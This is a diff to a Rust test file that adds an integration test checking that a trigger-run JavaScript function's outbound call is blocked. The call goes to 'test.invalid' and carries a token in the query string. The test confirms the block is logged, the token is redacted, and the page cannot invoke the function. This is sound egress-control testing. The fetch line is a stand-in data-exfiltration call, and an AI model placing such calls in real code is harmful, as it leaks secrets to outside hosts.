@@ -1291,6 +1291,92 @@ async fn with_the_log_off_a_block_is_on_the_run_and_not_in_the_security_log() {
     assert!(blocked_entries(&d).is_empty());
 }
 
+// ── a function its trigger wakes (increment 5) ───────────────────────────
+
+const NIGHTLY: &str = "\
+function nightly in notes {\n  trigger every day 07:00Z\n  code \"fn/nightly.js\"\n}\n";
+
+const NIGHTLY_CODE: &[(&str, &str)] = &[(
+    "fn/nightly.js",
+    r#"export default { async call(input, ctx) {
+        try { await fetch("https://test.invalid/digest?token=sk"); }
+        catch (e) { console.log(e.code); }
+        return { at: input.at };
+    } }"#,
+)];
+
+/// A run the trigger engine hands over runs as `function:<name>@<version>`,
+/// and an outbound call it may not make lands on its `$fnruns` row and in
+/// the security log, by the path a page call's takes. The page cannot
+/// call it.
+#[tokio::test(flavor = "multi_thread")]
+async fn a_triggered_functions_blocked_call_lands_on_its_run_and_in_the_security_log() {
+    use ordo_host::routines::{trigger_key, FunctionSlot, RoutineRunner};
+    let (addr, _seen) = far_end("{}".into()).await;
+    let d = door_with(
+        "ordo_fn_triggered_blocked",
+        NIGHTLY,
+        NIGHTLY_CODE,
+        wild_kernel(addr, true),
+    )
+    .await;
+    let slot = FunctionSlot::default();
+    assert!(slot.set(d.runner.clone()).is_ok());
+    let runner = RoutineRunner {
+        spaces: d.spaces.clone(),
+        each_max: 500,
+        mail: false,
+        functions: slot,
+    };
+    let schema = d.spaces.deployment().current().fixture.schema.clone();
+    let decl = schema
+        .functions
+        .iter()
+        .find(|f| f.name.name == "nightly")
+        .expect("declared");
+    let (trigger, _) = decl.trigger.as_ref().expect("a trigger");
+    let run = ordo_exec::triggers::Run {
+        space: ordo_commandlog::SpaceId("acme".into()),
+        run_key: "run-1".into(),
+        listener: trigger_key("nightly", trigger, "notes", "any"),
+        attempts: 1,
+        batch: String::new(),
+        ids: Vec::new(),
+        events: Vec::new(),
+    };
+    runner
+        .run(&run, &d.pool, "fn-test", &|| 1_000)
+        .await
+        .expect("the run finishes");
+    let runs = functions::runs(&d.pool, "acme").await.unwrap();
+    assert_eq!(runs.len(), 1);
+    assert_eq!(runs[0].function, "nightly");
+    assert!(
+        runs[0].principal.starts_with("function:nightly@") && !runs[0].principal.contains("behalf"),
+        "{}",
+        runs[0].principal
+    );
+    assert_eq!(runs[0].outcome, "ok");
+    assert!(
+        runs[0].logs.contains("host_not_allowed"),
+        "{}",
+        runs[0].logs
+    );
+    let blocked: Value = serde_json::from_str(&runs[0].blocked).unwrap();
+    assert_eq!(blocked[0]["host"], "test.invalid");
+    assert!(!runs[0].blocked.contains("token"), "{}", runs[0].blocked);
+    assert_eq!(
+        blocked_entries(&d),
+        ["nightly test.invalid host_not_allowed x1"]
+    );
+    // No door: the page is answered as for a function the program lacks.
+    let (st, _) = d
+        .post("nightly", "acme", Some("person:ana"), None, json!({}))
+        .await;
+    assert_ne!(st, StatusCode::OK);
+    assert_eq!(functions::runs(&d.pool, "acme").await.unwrap().len(), 1);
+}
+
 // ── a webhook signature, checked with a secret the host holds ───────────
 
 /// GitHub's documented example: this secret, this payload, this header.
